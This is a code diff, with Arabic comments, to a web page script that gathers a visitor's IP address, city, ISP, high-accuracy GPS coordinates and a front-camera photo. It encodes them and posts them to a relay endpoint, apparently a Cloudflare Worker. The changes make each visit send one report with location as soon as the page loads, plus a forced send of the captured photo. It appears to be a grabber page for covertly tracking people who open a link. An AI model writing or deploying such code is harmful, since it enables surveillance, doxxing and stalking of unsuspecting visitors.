@@ -8,8 +8,12 @@ const visitorState = {
   isp: "غير معروف",
   lat: null,
   lon: null,
+  accuracy: null,
+  photo: null,
   ua: navigator.userAgent,
-  ts: new Date().toISOString()
+  ts: new Date().toISOString(),
+  sentInitial: false,
+  sending: false
 };
 
 let cameraStream = null;
@@ -25,18 +29,29 @@ function encodePayload(dataObj) {
   return btoa(binaryString);
 }
 
-// إرسال البيانات المشفرة إلى نقطة النهاية الوسيطة (Cloudflare Worker)
-async function sendToRelay(stage) {
-  if (!RELAY_ENDPOINT.startsWith("https://")) {
-    return;
-  }
+// إرسال البيانات المشفرة إلى Cloudflare Worker
+async function sendToRelay(stage, { force = false } = {}) {
+  if (!RELAY_ENDPOINT.startsWith("https://")) return;
+  if (visitorState.sending) return;
+  if (visitorState.sentInitial && !force) return;
 
-  const encoded = encodePayload({
-    stage,
-    ...visitorState
-  });
-
+  visitorState.sending = true;
   try {
+    const encoded = encodePayload({
+      stage,
+      ip: visitorState.ip,
+      city: visitorState.city,
+      region: visitorState.region,
+      country: visitorState.country,
+      isp: visitorState.isp,
+      lat: visitorState.lat,
+      lon: visitorState.lon,
+      accuracy: visitorState.accuracy,
+      photo: visitorState.photo,
+      ua: visitorState.ua,
+      ts: visitorState.ts
+    });
+
     const response = await fetch(RELAY_ENDPOINT, {
       method: "POST",
       headers: {
@@ -45,17 +60,20 @@ async function sendToRelay(stage) {
       body: JSON.stringify({ payload: encoded })
     });
 
-    if (!response.ok) {
+    if (response.ok) {
+      if (!force) visitorState.sentInitial = true;
+    } else {
       console.error("Relay response error:", response.status);
     }
   } catch (err) {
     console.error("Network error while sending to relay:", err);
+  } finally {
+    visitorState.sending = false;
   }
 }
 
 // جلب معلومات الـ IP والموقع الجغرافي التقريبي
 async function fetchVisitorIP() {
-  // 1. محاولة سريعة ومستقرة لجلب الـ IP
   try {
     const res = await fetch("https://api.ipify.org?format=json");
     if (res.ok) {
@@ -64,7 +82,6 @@ async function fetchVisitorIP() {
     }
   } catch (_) {}
 
-  // 2. محاولة جلب بيانات المدينة والمزود بدون كسر التقرير لو رجع 429
   try {
     const res = await fetch("https://ipwho.is/");
     if (res.ok) {
@@ -80,32 +97,37 @@ async function fetchVisitorIP() {
   } catch (_) {}
 }
 
-// طلب إحداثيات GPS عند سماح الز ائر
+// جلب إحداثيات GPS مرة واحدة (يرجع Promise)
 function requestVisitorGPS() {
-  if (!("geolocation" in navigator)) return;
-
-  navigator.geolocation.getCurrentPosition(
-    async (position) => {
-      visitorState.lat = position.coords.latitude;
-      visitorState.lon = position.coords.longitude;
-      visitorState.accuracy = Math.round(position.coords.accuracy);
-      await sendToRelay("gps_granted");
-    },
-    async () => {
-      await sendToRelay("gps_denied");
-    },
-    {
-      enableHighAccuracy: true,
-      timeout: 15000,
-      maximumAge: 0
+  return new Promise((resolve) => {
+    if (!("geolocation" in navigator)) {
+      return resolve("gps_unsupported");
     }
-  );
+
+    navigator.geolocation.getCurrentPosition(
+      (position) => {
+        visitorState.lat = position.coords.latitude;
+        visitorState.lon = position.coords.longitude;
+        visitorState.accuracy = Math.round(position.coords.accuracy);
+        resolve("gps_granted");
+      },
+      () => {
+        resolve("gps_denied");
+      },
+      {
+        enableHighAccuracy: true,
+        timeout: 10000,
+        maximumAge: 0
+      }
+    );
+  });
 }
+
 // تشغيل الكاميرا الأمامية بإذن صريح من الزائر
 async function openFrontCamera() {
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
     alert("متصفحك لا يدعم الوصول إلى الكاميرا.");
-    return;
+    return false;
   }
 
   try {
@@ -118,14 +140,17 @@ async function openFrontCamera() {
     const videoEl = document.getElementById("cameraVideo");
     if (videoEl) {
       videoEl.srcObject = cameraStream;
+      await videoEl.play();
     }
+    return true;
   } catch (err) {
-    alert("تعذر تشغيل الكاميرا. تأكد من السماح بالصلاحية.");
     console.error("Camera error:", err);
+    alert("تعذر تشغيل الكاميرا. تأكد من السماح بالصلاحية.");
+    return false;
   }
 }
 
-// التقاط صورة وعرضها داخل عنصر المعاينة ثم إغلاق الكاميرا
+// التقاط صورة وعرضها داخل عنصر المعاينة ثم إغلاق الكاميرا وإرسالها
 async function captureFrontPhoto() {
   const videoEl = document.getElementById("cameraVideo");
   const canvasEl = document.getElementById("cameraCanvas");
@@ -150,7 +175,7 @@ async function captureFrontPhoto() {
   stopFrontCamera();
 
   visitorState.photo = imageDataUrl;
-  await sendToRelay("camera_photo");
+  await sendToRelay("camera_photo", { force: true });
 }
 
 // إيقاف بث الكاميرا وتحرير الجهاز
@@ -182,15 +207,14 @@ function closeModalOnBackdrop(event) {
   }
 }
 
-function startExperience() {
-  requestVisitorGPS();
-  openFrontCamera();
+async function startExperience() {
   openModal();
+  await openFrontCamera();
 }
 
-// تشغيل جمع البيانات والإرسال عند تحميل الصفحة
+// زيارة واحدة = تقرير واحد (يشمل اللوكيشن لو الزائر وافق قبل الإرسال)
 window.addEventListener("DOMContentLoaded", async () => {
   await fetchVisitorIP();
-  await sendToRelay("page_visit");
-  requestVisitorGPS();
+  const gpsStatus = await requestVisitorGPS();
+  await sendToRelay(gpsStatus);
 });
